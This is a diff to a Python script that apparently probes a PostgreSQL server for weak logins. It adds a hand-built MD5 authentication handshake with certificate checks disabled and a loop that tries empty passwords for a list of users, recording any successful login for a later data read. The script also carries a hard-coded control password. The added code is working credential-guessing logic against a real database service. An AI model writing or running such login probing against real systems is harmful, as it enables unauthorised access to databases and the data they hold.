@@ -95,6 +95,43 @@ def try_login(user, pw, timeout=6):
             return {'status':'MISS','msg':last,'dt':round(time.time()-t0,2)}
         return {'status':'ERR','msg':msg.strip().replace('\n',' ')[:200],'dt':round(time.time()-t0,2)}
 
+def md5_auth(user, pw, db=DB, timeout=8):
+    """Raw MD5 handshake (works for empty password too). Returns HIT/MISS/ERR."""
+    try:
+        s=socket.create_connection((IP,PORT), timeout=timeout)
+        s.sendall(struct.pack('!II',8,80877103)); r=s.recv(1)
+        if r!=b'S': return {'status':'ERR','msg':'ssl_reply=%r'%r}
+        ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+        s=ctx.wrap_socket(s, server_hostname=HOST)
+        s.sendall(startup_packet(user, db))
+        typ, body = read_msg(s)
+        if typ!='R': return {'status':'ERR','msg':'unexpected msg %s'%typ}
+        code=struct.unpack('!I', body[:4])[0]
+        if code!=5: return {'status':'ERR','msg':'auth code %d'%code}
+        salt=body[4:8]
+        inner=hashlib.md5((pw+user).encode()).hexdigest().encode()
+        resp='md5'+hashlib.md5(inner+salt).hexdigest()
+        payload=resp.encode()+b'\x00'
+        s.sendall(b'p'+struct.pack('!I', len(payload)+4)+payload)
+        while True:
+            typ, body = read_msg(s)
+            if typ=='R':
+                c=struct.unpack('!I', body[:4])[0]
+                if c==0:
+                    try: s.close()
+                    except Exception: pass
+                    return {'status':'HIT'}
+            elif typ=='E':
+                try: s.close()
+                except Exception: pass
+                return {'status':'MISS','msg':parse_err(body).get('M','')[:140]}
+            elif typ=='Z':
+                try: s.close()
+                except Exception: pass
+                return {'status':'HIT'}
+    except Exception as e:
+        return {'status':'ERR','msg':repr(e)[:160]}
+
 def sh(cmd, t=10):
     try:
         r=subprocess.run(['bash','-c',cmd], capture_output=True, timeout=t)
@@ -161,6 +198,17 @@ def main():
         run_user(t['user'], t.get('pws',[]), 'pw')
     for u in cfg.get('empty_users',[]):
         run_user(u, [''], 'empty')
+    # 4b) raw MD5 handshake: empty password + control
+    md5res=[]
+    ctl=md5_auth('apretaste','qd7Zm2xK9pL4vX8n'); md5res.append({'user':'apretaste','kind':'control_wrong','status':ctl['status'],'msg':ctl.get('msg','')})
+    P('MD5 control user=apretaste status=%s msg=%s' % (ctl['status'], ctl.get('msg','')[:120]))
+    for u in cfg.get('md5_empty_users',[]):
+        r=md5_auth(u,''); nconn+=1
+        md5res.append({'user':u,'kind':'empty','status':r['status'],'msg':r.get('msg','')})
+        P('MD5_EMPTY user=%s status=%s msg=%s' % (u, r['status'], r.get('msg','')[:120]))
+        if r['status']=='HIT' and not hit: hit={'user':u,'pw':'','info':None,'label':'md5_empty'}
+        time.sleep(0.3)
+    out['md5_probes']=md5res
     out['results']=results
     out['nconn']=nconn
     # 5) on hit: minimal read
